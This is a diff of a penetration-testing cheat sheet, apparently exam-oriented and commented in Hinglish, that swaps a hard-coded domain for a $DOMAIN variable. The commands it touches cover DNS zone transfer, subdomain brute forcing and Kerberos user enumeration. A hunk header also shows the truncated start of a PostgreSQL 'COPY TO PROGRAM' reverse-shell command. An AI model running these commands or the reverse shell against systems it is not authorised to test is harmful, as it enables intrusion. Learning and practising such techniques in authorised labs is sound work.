@@ -523,15 +523,15 @@ nmap --script smtp-open-relay $IP -p25
 <summary>🌐 4.4 DNS --- Port 53</summary>
 <p><code>[PORT:53] [SERVICE:DNS]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── BASIC QUERIES ──
-dig @$IP domain.com
-for t in A MX TXT NS SOA; do dig @$IP domain.com $t; done   # ANY zyadatar servers par refused/blocked hai aur deprecated hai — refused ANY kuch saabit nahi karta
-nslookup domain.com $IP
+dig @$IP $DOMAIN
+for t in A MX TXT NS SOA; do dig @$IP $DOMAIN $t; done   # ANY zyadatar servers par refused/blocked hai aur deprecated hai — refused ANY kuch saabit nahi karta
+nslookup $DOMAIN $IP
 
 # ── ZONE TRANSFER (bhaari info dump — HAMESHA try karo) ──
-dig axfr @$IP domain.com
+dig axfr @$IP $DOMAIN
 # Zone = cert/banner wala domain (SOA jawab ka 1st field NS naam hai, zone nahi) — use dig SOA se mat nikalo.
 # dnsrecon:
-dnsrecon -d domain.com -t axfr -n $IP
+dnsrecon -d $DOMAIN -t axfr -n $IP
 # Agar zone transfer kaam kare — mile hue SAARE hosts /etc/hosts me jodo
 
 # ── REVERSE DNS ──
@@ -539,14 +539,14 @@ dig -x $IP @$IP
 nmap -R -sL $SCOPE_CIDR    # Sirf exact in-scope CIDR ka reverse lookup karo (SCOPE_CIDR §2.1 me Exam Control Panel se define hai — CIDR ka andaza kabhi mat lagao)
 
 # ── SUBDOMAIN BRUTE FORCE ──
-dnsrecon -d domain.com -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt -n $IP
-gobuster dns -d domain.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r $IP:53
-fierce --domain domain.com --dns-servers $IP
-amass enum -d domain.com -r $IP
+dnsrecon -d $DOMAIN -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt -n $IP
+gobuster dns -d $DOMAIN -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r $IP:53
+fierce --domain $DOMAIN --dns-servers $IP
+amass enum -d $DOMAIN -r $IP
 
 # ── DNSSEC ──
-dig @$IP domain.com DNSKEY
-dig @$IP domain.com DS
+dig @$IP $DOMAIN DNSKEY
+dig @$IP $DOMAIN DS
 
 # ── TIPS ──
 # TCP par DNS = zone transfer
@@ -1395,9 +1395,9 @@ psql -h $IP -U postgres -c "COPY (SELECT '') TO PROGRAM 'bash -c ''bash -i &gt;&
 
 # ── KERBEROS (88) ──
 # Poore Kerb attacks ke liye Active Directory section dekho
-nmap --script krb5-enum-users --script-args krb5-enum-users.realm=domain.com -p88 $IP
+nmap --script krb5-enum-users --script-args krb5-enum-users.realm=$DOMAIN -p88 $IP
 # Chhoti evidence wali list behtar hai; default me mega-list enumeration se bacho.
-kerbrute userenum -d domain.com users.txt --dc $IP -o valid_users.txt
+kerbrute userenum -d $DOMAIN users.txt --dc $IP -o valid_users.txt
 </code></pre>
 </details>
 <hr/>
